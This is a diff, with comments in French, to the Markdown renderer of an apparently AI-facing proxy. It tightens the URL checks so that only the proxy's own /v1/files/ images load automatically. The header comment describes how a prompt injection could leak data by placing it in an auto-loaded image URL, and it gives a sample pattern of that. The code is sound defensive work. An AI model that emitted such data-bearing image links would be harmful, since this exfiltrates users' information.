@@ -6,7 +6,8 @@
   SÛR PAR CONSTRUCTION : tout le texte est échappé d'abord, puis seules
   des balises connues sont produites — aucun HTML du modèle ne passe.
   Les liens et images n'acceptent que http(s), mailto et les chemins du
-  proxy (/v1/files/… : les fichiers rendus par les outils). Une image
+  proxy. Une image du proxy (/v1/files/… : les fichiers rendus par les
+  outils) se charge d'office, elle seule. Une image
   d'un AUTRE site n'est pas chargée d'office : sa simple requête suffirait
   à exfiltrer ce qu'une injection de prompt aurait mis dans l'URL
   (`![](https://site/?q=<données>)`). Elle devient un bouton
@@ -26,11 +27,21 @@ export const Markdown = (() => {
   const esc = (s) => String(s).replace(/&/g, "&amp;").replace(/</g, "&lt;")
     .replace(/>/g, "&gt;").replace(/"/g, "&quot;").replace(/'/g, "&#39;");
 
+  // Les fichiers du proxy, seuls chargés d'office : toute autre adresse du
+  // même site partirait avec le cookie de la page. L'adresse se lit comme le
+  // navigateur la lira : `/\hôte` est un autre site, `..` remonte.
+  function ownFile(u) {
+    try {
+      const { origin, pathname } = new URL(u.replace(/&amp;/g, "&"), "https://proxy.invalid/");
+      return origin === "https://proxy.invalid" && pathname.startsWith("/v1/files/");
+    } catch { return false; }
+  }
+
   // URL déjà ÉCHAPPÉE (le texte l'est avant toute analyse).
   function safeUrl(u) {
     u = u.trim();
     if (u.includes("\u0000")) return null;   // un jeton : jamais dans une URL
-    if (/^(https?:|mailto:)/i.test(u) || /^\/(?!\/)/.test(u) || /^#/.test(u)) {
+    if (/^(https?:|mailto:)/i.test(u) || /^\/(?![/\\])/.test(u) || /^#/.test(u)) {
       return u;
     }
     return null;
@@ -59,6 +70,7 @@ export const Markdown = (() => {
           return hold(`<button type="button" class="md-img-load" data-src="${ok}" data-alt="${alt}"`
             + ` title="${ok}">Afficher l'image${alt ? " « " + alt + " »" : ""} (${host})</button>`);
         }
+        if (!ownFile(ok)) return all;
         return hold(`<a href="${ok}" target="_blank" rel="noopener noreferrer">`
           + `<img src="${ok}" alt="${alt}" loading="lazy"></a>`);
       });
